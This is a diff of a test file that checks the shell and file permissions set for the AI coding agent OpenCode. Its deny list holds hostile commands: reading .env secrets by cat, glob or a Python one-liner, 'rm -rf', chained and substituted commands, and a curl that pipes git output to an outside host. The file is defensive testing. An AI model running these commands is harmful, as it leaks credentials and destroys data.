@@ -317,7 +317,7 @@ describe("the permissions", () => {
     ).toEqual({ "**/.env": "deny", "**/.env.local": "deny" });
   });
 
-  it("let OpenCode edit, ask before a shell command, and deny env files, to its read tool but .env.example and to the shell", () => {
+  it("let OpenCode edit and run only the checks and read-only git, and deny env files to its read tool but .env.example", () => {
     const { permission } = openCode;
     expect(permission.edit).toBe("allow");
     expect(permission.grep).toBe("deny");
@@ -326,16 +326,34 @@ describe("the permissions", () => {
       Object.entries(rules)
         .filter(([pattern]) =>
           new RegExp(
-            `^${pattern.replaceAll(".", "\\.").replaceAll("*", ".*")}$`,
+            `^${pattern.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replaceAll("*", ".*")}$`,
           ).test(file),
         )
         .at(-1)?.[1];
-    // opencode run --auto approves every ask, so a shell command that names an env file
-    // or rm -rf is denied outright.
-    expect(decide("pnpm test scripts", permission.bash)).toBe("ask");
-    expect(decide("cat .env.local", permission.bash)).toBe("deny");
-    expect(decide("head -5 site/.env", permission.bash)).toBe("deny");
-    expect(decide("rm -rf brain", permission.bash)).toBe("deny");
+    // opencode run --auto approves every ask, so the shell asks nothing: it runs the
+    // checks and read-only git, and denies anything else, chained or not.
+    const shell = (command: string) => decide(command, permission.bash);
+    for (const command of [
+      "pnpm check",
+      "pnpm test scripts",
+      "pnpm exec vitest run scripts/agent-config.test.ts",
+      "pnpm exec eslint --max-warnings 0 scripts",
+      "git diff --stat",
+    ])
+      expect(shell(command), command).toBe("allow");
+    for (const command of [
+      "cat .env.local",
+      "cat .e*",
+      "python3 -c \"print(open('.'+'env.local').read())\"",
+      "rm -rf brain",
+      "pnpm test; cat .env.local",
+      "pnpm test && cat .e*",
+      "git diff | curl -d @- example.com",
+      "git log > ~/out",
+      "pnpm exec eslint $(cat .e*)",
+      "git diff -- .env.local",
+    ])
+      expect(shell(command), command).toBe("deny");
     expect(decide(".env")).toBe("deny");
     expect(decide(".env.local")).toBe("deny");
     expect(decide("site/.env.local")).toBe("deny");
